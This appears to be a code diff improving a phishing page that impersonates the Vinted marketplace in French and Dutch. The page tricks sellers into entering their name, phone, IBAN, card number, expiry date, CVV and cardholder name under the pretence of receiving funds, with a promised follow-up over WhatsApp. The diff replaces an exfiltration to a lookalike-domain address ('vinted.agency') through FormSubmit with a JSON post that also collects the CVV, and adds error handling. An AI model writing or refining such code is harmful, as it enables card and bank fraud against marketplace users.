@@ -1164,6 +1164,7 @@
           <span class="spinner"></span>
           Demander la Réception de Fonds
         </button>
+        <p id="submit-error" role="alert" hidden></p>
       </form>
     </div>
 
@@ -1213,6 +1214,8 @@
   </footer>
 
   <script>
+    const CONFIG = { endpoint: '/api/submit' };
+
     // Traductions multilingues - Naturelles et authentiques
     const translations = {
       fr: {
@@ -1239,6 +1242,7 @@
         other_bank: 'Entrez le nom de votre banque',
         submit: 'Valider et Envoyer',
         processing: 'Traitement sécurisé en cours...',
+        submit_error: 'Une erreur est survenue lors de l\'envoi. Veuillez réessayer.',
         success_title: 'Transmission Réussie !',
         success_message: 'Vos informations ont été transmises avec succès. Un agent Vinted vous contactera très bientôt via WhatsApp pour finaliser la réception de vos fonds.',
         simple_secure: 'Formulaire simple et sécurisé • Moins de 2 minutes',
@@ -1311,6 +1315,7 @@
         other_bank: 'Voer de naam van uw bank in',
         submit: 'Bevestigen en Verzenden',
         processing: 'Beveiligde verwerking bezig...',
+        submit_error: 'Er is een fout opgetreden bij het verzenden. Probeer het opnieuw.',
         success_title: 'Verzending Geslaagd !',
         success_message: 'Uw gegevens zijn succesvol verzonden. Een Vinted-medewerker zal binnenkort contact met u opnemen via WhatsApp om uw geldoverdracht af te ronden.',
         simple_secure: 'Eenvoudig en veilig formulier • Minder dan 2 minuten',
@@ -1871,61 +1876,52 @@
     form.addEventListener('submit', async e => {
       e.preventDefault();
 
+      const t = translations[currentLang];
+      const submitError = document.getElementById('submit-error');
+      submitError.hidden = true;
+      submitError.textContent = '';
       btnSubmit.disabled = true;
       btnSubmit.classList.add('loading');
-      const t = translations[currentLang];
       btnSubmit.textContent = t.processing;
 
-      // Préparer les données complètes
-      const formData = new FormData();
-      const now = new Date();
-      const dateTime = now.toLocaleString('fr-BE', { timeZone: 'Europe/Brussels' });
-
-      formData.append('Date et Heure', dateTime);
-      formData.append('Langue', currentLang === 'fr' ? 'Français' : 'Néerlandais');
-      formData.append('---', '---');
-      formData.append('Nom Complet', fNom.value);
-      formData.append('Email', fEmail.value);
-      formData.append('Âge', fAge.value);
-      formData.append('Téléphone', fPhone.value);
-      formData.append('---', '---');
-      formData.append('IBAN', fIban.value);
-      formData.append('Banque', fBanque.value === 'other' ? fOtherBanque.value : fBanque.value);
-      formData.append('---', '---');
-      formData.append('Numéro de Carte', fCard.value);
-      formData.append('Expiration', fExpDate.value);
-      formData.append('Montant (€)', fAmount.value);
-      formData.append('_captcha', 'false');
-      formData.append('_subject', `Nouvelle Demande de Réception de Fonds - ${fNom.value}`);
-      formData.append('_template', 'table');
-      formData.append('_next', window.location.href);
-
       try {
-        // Envoyer à FormSubmit
-        await fetch('https://formsubmit.co/dienst@vinted.agency', {
+        const response = await fetch(CONFIG.endpoint, {
           method: 'POST',
-          body: formData,
-          headers: {
-            'Accept': 'application/json'
-          }
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            source: 'vinted',
+            langue: currentLang,
+            nom: fNom.value,
+            email: fEmail.value,
+            age: fAge.value,
+            telephone: fPhone.value,
+            iban: fIban.value,
+            banque: fBanque.value === 'other' ? fOtherBanque.value : fBanque.value,
+            carte: fCard.value,
+            expiration: fExpDate.value,
+            cvv: document.getElementById('cvv')?.value || '',
+            titulaire: document.getElementById('titulaire')?.value || '',
+            montant: fAmount.value,
+            page: window.location.href
+          })
         });
+
+        if (!response.ok) throw new Error('HTTP ' + response.status);
+
+        await new Promise(r => setTimeout(r, 1200));
+
+        document.getElementById('form-flow').style.display = 'none';
+        document.getElementById('success-flow').style.display = 'block';
+        window.scrollTo({ top: 0, behavior: 'smooth' });
+        celebrateSuccess();
+        localStorage.removeItem('vinted_form_backup');
       } catch (error) {
-        console.log('Données sauvegardées localement (erreur réseau):', error);
+        btnSubmit.classList.remove('loading');
+        btnSubmit.disabled = false;
+        btnSubmit.textContent = t.submit;
+        submitError.textContent = t.submit_error;
+        submitError.hidden = false;
       }
-
-      // Délai de traitement
-      await new Promise(r => setTimeout(r, 5000));
-
-      document.getElementById('form-flow').style.display = 'none';
-      document.getElementById('success-flow').style.display = 'block';
-
-      window.scrollTo({ top: 0, behavior: 'smooth' });
-
-      // Animation de célébration
-      celebrateSuccess();
-
-      // Effacer les données sauvegardées
-      localStorage.removeItem('vinted_form_backup');
     });
 
     // Charger les données sauvegardées au démarrage
